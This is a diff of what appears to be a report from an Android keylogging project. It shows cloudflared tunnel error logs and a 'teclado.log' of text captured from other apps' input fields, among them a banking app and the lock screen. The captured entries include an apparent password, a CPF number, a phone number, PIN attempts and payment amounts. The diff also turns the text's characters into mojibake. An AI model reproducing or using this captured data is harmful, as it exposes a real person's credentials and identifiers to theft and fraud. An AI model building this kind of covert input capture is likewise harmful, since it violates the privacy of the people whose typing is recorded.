-2026-12-14T19:40:37Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
-2026-12-14T19:40:42Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
-2026-12-14T19:40:42Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
-2026-12-14T19:40:47Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
-2026-12-14T19:40:47Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
-2026-12-14T19:40:52Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
-2026-12-14T19:40:52Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
-2026-12-14T19:40:57Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
-2026-12-14T19:40:57Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:32Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:32Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=k7r2m9x4v1n8b5q3z6w0t9y2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:37Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:37Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=k7r2m9x4v1n8b5q3z6w0t9y2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:42Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:42Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=k7r2m9x4v1n8b5q3z6w0t9y2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:47Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:47Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=k7r2m9x4v1n8b5q3z6w0t9y2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:52Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:52Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=k7r2m9x4v1n8b5q3z6w0t9y2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:57Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:57Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=k7r2m9x4v1n8b5q3z6w0t9y2 event=0 ip=198.41.192.67 type=http
 
 ----- hs_err_pid17556.log (65455 bytes) -----
 0x00007ffee4f90000 - 0x00007ffee5013000 	C:\Windows\System32\fwpuclnt.dll
@@ -1698,57 +1698,57 @@ vm_info: OpenJDK 64-Bit Server VM (25.0.4.1+1-LTS) for windows-amd64 JRE (25.0.4
 END.
 
 ----- teclado.log (49818 bytes) -----
-2026-12-01 18:14:33	124592	com.android.systemui/campo	= ••••
-2026-12-01 18:18:47	124592	br.com.intermedium/campo	= •
+2026-12-01 18:14:33	124592	com.android.systemui/campo	= â€¢â€¢â€¢â€¢
+2026-12-01 18:18:47	124592	br.com.intermedium/campo	= â€¢
 2026-12-01 18:18:49	124592	br.com.intermedium/campo	= Fabiano
 2026-12-01 18:18:50	124592	br.com.intermedium/campo	= Fabiano.
 2026-12-01 18:18:50	124592	br.com.intermedium/campo	= Fabiano.1
-2026-12-01 18:21:37	124592	br.com.intermedium/campo	= •
-2026-12-01 18:21:37	124592	br.com.intermedium/campo	= ••••••
-2026-12-01 18:21:39	124592	br.com.intermedium/campo	= ••••••••
-2026-12-01 18:21:39	124592	br.com.intermedium/campo	= •••••••••
-2026-12-01 18:21:57	124592	br.com.intermedium/campo	= ••
-2026-12-01 18:22:00	124592	br.com.intermedium/campo	= ••••••••
-2026-12-01 18:22:06	124592	br.com.intermedium/campo	= •••••••••
-2026-12-01 18:22:06	124592	br.com.intermedium/campo	= ••
-2026-12-01 18:22:08	124592	br.com.intermedium/campo	= •
-2026-12-01 18:22:09	124592	br.com.intermedium/campo	= ••••
-2026-12-01 18:22:09	124592	br.com.intermedium/campo	= ••••••
-2026-12-01 18:22:10	124592	br.com.intermedium/campo	= ••••••••
-2026-12-01 18:22:11	124592	br.com.intermedium/campo	= •••••••••
+2026-12-01 18:21:37	124592	br.com.intermedium/campo	= â€¢
+2026-12-01 18:21:37	124592	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-01 18:21:39	124592	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-01 18:21:39	124592	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-01 18:21:57	124592	br.com.intermedium/campo	= â€¢â€¢
+2026-12-01 18:22:00	124592	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-01 18:22:06	124592	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-01 18:22:06	124592	br.com.intermedium/campo	= â€¢â€¢
+2026-12-01 18:22:08	124592	br.com.intermedium/campo	= â€¢
+2026-12-01 18:22:09	124592	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢
+2026-12-01 18:22:09	124592	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-01 18:22:10	124592	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-01 18:22:11	124592	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢
 2026-12-01 18:22:53	124592	br.com.intermedium/campo	= 052.565.740-19
-2026-12-01 18:23:03	124592	br.com.intermedium/campo	=  0,01
-2026-12-01 18:23:04	124592	br.com.intermedium/campo	=  0,10
-2026-12-01 18:23:05	124592	br.com.intermedium/campo	=  10,00
-2026-12-01 18:23:05	124592	br.com.intermedium/campo	=  10.000,00
-2026-12-01 18:23:06	124592	br.com.intermedium/campo	=  1.000.000,00
-2026-12-01 18:23:06	124592	br.com.intermedium/campo	=  1.000.000.000,00
-2026-12-11 11:26:30	9d6466	br.com.intermedium/campo	= •
-2026-12-11 11:26:32	9d6466	br.com.intermedium/campo	= ••
-2026-12-11 11:26:33	9d6466	br.com.intermedium/campo	= •••
-2026-12-11 11:26:33	9d6466	br.com.intermedium/campo	= ••••
-2026-12-11 11:26:33	9d6466	br.com.intermedium/campo	= •••••
-2026-12-11 11:26:34	9d6466	br.com.intermedium/campo	= ••••••
-2026-12-11 11:26:34	9d6466	br.com.intermedium/campo	= •••••••
-2026-12-11 11:26:35	9d6466	br.com.intermedium/campo	= ••••••••
-2026-12-11 11:26:35	9d6466	br.com.intermedium/campo	= •••••••••
-2026-12-11 11:26:36	9d6466	br.com.intermedium/campo	= ••••••••••
+2026-12-01 18:23:03	124592	br.com.intermedium/campo	= Â 0,01
+2026-12-01 18:23:04	124592	br.com.intermedium/campo	= Â 0,10
+2026-12-01 18:23:05	124592	br.com.intermedium/campo	= Â 10,00
+2026-12-01 18:23:05	124592	br.com.intermedium/campo	= Â 10.000,00
+2026-12-01 18:23:06	124592	br.com.intermedium/campo	= Â 1.000.000,00
+2026-12-01 18:23:06	124592	br.com.intermedium/campo	= Â 1.000.000.000,00
+2026-12-11 11:26:30	9d6466	br.com.intermedium/campo	= â€¢
+2026-12-11 11:26:32	9d6466	br.com.intermedium/campo	= â€¢â€¢
+2026-12-11 11:26:33	9d6466	br.com.intermedium/campo	= â€¢â€¢â€¢
+2026-12-11 11:26:33	9d6466	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢
+2026-12-11 11:26:33	9d6466	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢
+2026-12-11 11:26:34	9d6466	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-11 11:26:34	9d6466	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-11 11:26:35	9d6466	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-11 11:26:35	9d6466	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢
+2026-12-11 11:26:36	9d6466	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢
 2026-12-11 11:29:23	9d6466	br.com.intermedium/campo	= (51) 99907-3105
-2026-12-11 11:29:39	9d6466	br.com.intermedium/campo	=  0,08
-2026-12-11 11:29:40	9d6466	br.com.intermedium/campo	=  0,80
-2026-12-11 11:29:41	9d6466	br.com.intermedium/campo	=  8,00
-2026-12-11 11:29:41	9d6466	br.com.intermedium/campo	=  80,00
-2026-12-11 11:29:42	9d6466	br.com.intermedium/campo	=  800,00
+2026-12-11 11:29:39	9d6466	br.com.intermedium/campo	= Â 0,08
+2026-12-11 11:29:40	9d6466	br.com.intermedium/campo	= Â 0,80
+2026-12-11 11:29:41	9d6466	br.com.intermedium/campo	= Â 8,00
+2026-12-11 11:29:41	9d6466	br.com.intermedium/campo	= Â 80,00
+2026-12-11 11:29:42	9d6466	br.com.intermedium/campo	= Â 800,00
 2026-12-11 11:46:29	9d6466	io.cloudwalk.infinitepaydash/campo	= (51) 99907-3105
-2026-12-13 14:52:54	f84eb8	br.com.intermedium/campo	= ••••••••••
+2026-12-13 14:52:54	f84eb8	br.com.intermedium/campo	= â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢â€¢
 2026-12-13 14:58:07	c2b75d	com.android.systemui/campo	= 2
 2026-12-13 14:58:07	c2b75d	com.android.systemui/campo	= 20
-2026-12-13 14:58:08	c2b75d	com.android.systemui/campo	= •01
-2026-12-13 14:58:08	c2b75d	com.android.systemui/campo	= ••13
+2026-12-13 14:58:08	c2b75d	com.android.systemui/campo	= â€¢01
+2026-12-13 14:58:08	c2b75d	com.android.systemui/campo	= â€¢â€¢13
 2026-12-13 16:43:41	f84eb8	com.android.systemui/campo	= 0
-2026-12-13 16:43:41	f84eb8	com.android.systemui/campo	= •00
-2026-12-13 16:43:42	f84eb8	com.android.systemui/campo	= ••00
-2026-12-13 16:43:43	f84eb8	com.android.systemui/campo	= ••
+2026-12-13 16:43:41	f84eb8	com.android.systemui/campo	= â€¢00
+2026-12-13 16:43:42	f84eb8	com.android.systemui/campo	= â€¢â€¢00
+2026-12-13 16:43:43	f84eb8	com.android.systemui/campo	= â€¢â€¢
 2026-12-13 16:51:36	f84eb8	app.morphe.android.apps.youtube.music/campo	= V
 2026-12-13 16:51:36	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai t
 2026-12-13 16:51:36	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai toma
@@ -1768,16 +1768,16 @@ END.
 2026-12-13 16:51:44	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, falta de criatividade d
 2026-12-13 16:51:44	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, falta de criatividade do k
 2026-12-13 18:07:00	f84eb8	com.android.systemui/campo	= 0
-2026-12-13 18:07:00	f84eb8	com.android.systemui/campo	= •00
-2026-12-13 18:07:01	f84eb8	com.android.systemui/campo	= •••0
-2026-12-13 18:07:02	f84eb8	com.android.systemui/campo	= ••
+2026-12-13 18:07:00	f84eb8	com.android.systemui/campo	= â€¢00
+2026-12-13 18:07:01	f84eb8	com.android.systemui/campo	= â€¢â€¢â€¢0
+2026-12-13 18:07:02	f84eb8	com.android.systemui/campo	= â€¢â€¢
 2026-12-15 02:13:11	00f317	com.android.systemui/campo	= 0
-2026-12-15 02:13:12	00f317	com.android.systemui/campo	= •00
-2026-12-15 02:13:12	00f317	com.android.systemui/campo	= •••0
-2026-12-15 02:13:13	00f317	com.android.systemui/campo	= ••
+2026-12-15 02:13:12	00f317	com.android.systemui/campo	= â€¢00
+2026-12-15 02:13:12	00f317	com.android.systemui/campo	= â€¢â€¢â€¢0
+2026-12-15 02:13:13	00f317	com.android.systemui/campo	= â€¢â€¢
 2026-12-15 02:21:44	00f317	com.android.systemui/campo	= 0
-2026-12-15 02:21:45	00f317	com.android.systemui/campo	= •00
-2026-12-15 02:21:45	00f317	com.android.systemui/campo	= ••
+2026-12-15 02:21:45	00f317	com.android.systemui/campo	= â€¢00
+2026-12-15 02:21:45	00f317	com.android.systemui/campo	= â€¢â€¢
 
 ----- tunel.log (3106 bytes) -----
 [18:48:21] === tunel iniciado ===
@@ -1923,3 +1923,4 @@ VSCODE_PYTHON_AUTOACTIVATE_GUARD=1
 == 15. RESUMO
 ========================================================================
 arquivos: 124 | .py: 4 | erros de sintaxe: 0 | modulos ausentes: 0 | apks: 1 | logs: 5
+
